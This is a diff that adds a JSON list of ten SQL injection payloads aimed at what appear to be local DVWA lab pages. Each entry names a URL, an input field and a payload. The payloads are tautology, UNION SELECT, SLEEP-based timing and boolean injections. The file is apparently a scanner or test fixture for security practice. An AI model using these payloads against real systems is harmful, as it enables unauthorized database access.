@@ -1,0 +1,72 @@
+[
+    {
+        "url": "http://localhost:8080/vulnerabilities/sqli/",
+        "method": "get",
+        "input": "id",
+        "payload": "' OR 1=1--",
+        "type": "SQLi"
+    },
+    {
+        "url": "http://localhost:8080/vulnerabilities/sqli/",
+        "method": "get",
+        "input": "id",
+        "payload": "' UNION SELECT NULL, DATABASE()--",
+        "type": "SQLi"
+    },
+    {
+        "url": "http://localhost:8080/vulnerabilities/sqli/",
+        "method": "get",
+        "input": "id",
+        "payload": "1' AND SLEEP(5) --",
+        "type": "SQLi"
+    },
+    {
+        "url": "http://localhost:8080/vulnerabilities/sqli/",
+        "method": "get",
+        "input": "id",
+        "payload": "1' AND ASCII(65) = 65 --",
+        "type": "SQLi"
+    },
+    {
+        "url": "http://localhost:8080/vulnerabilities/sqli/",
+        "method": "get",
+        "input": "id",
+        "payload": "1' AND 1=1 --",
+        "type": "SQLi"
+    },
+    {
+        "url": "http://localhost:8080/vulnerabilities/brute/",
+        "method": "get",
+        "input": "username",
+        "payload": "' OR 1=1--",
+        "type": "SQLi"
+    },
+    {
+        "url": "http://localhost:8080/vulnerabilities/brute/",
+        "method": "get",
+        "input": "username",
+        "payload": "' UNION SELECT NULL, DATABASE()--",
+        "type": "SQLi"
+    },
+    {
+        "url": "http://localhost:8080/vulnerabilities/brute/",
+        "method": "get",
+        "input": "username",
+        "payload": "1' AND SLEEP(5) --",
+        "type": "SQLi"
+    },
+    {
+        "url": "http://localhost:8080/vulnerabilities/brute/",
+        "method": "get",
+        "input": "username",
+        "payload": "1' AND ASCII(65) = 65 --",
+        "type": "SQLi"
+    },
+    {
+        "url": "http://localhost:8080/vulnerabilities/brute/",
+        "method": "get",
+        "input": "username",
+        "payload": "1' AND 1=1 --",
+        "type": "SQLi"
+    }
+]
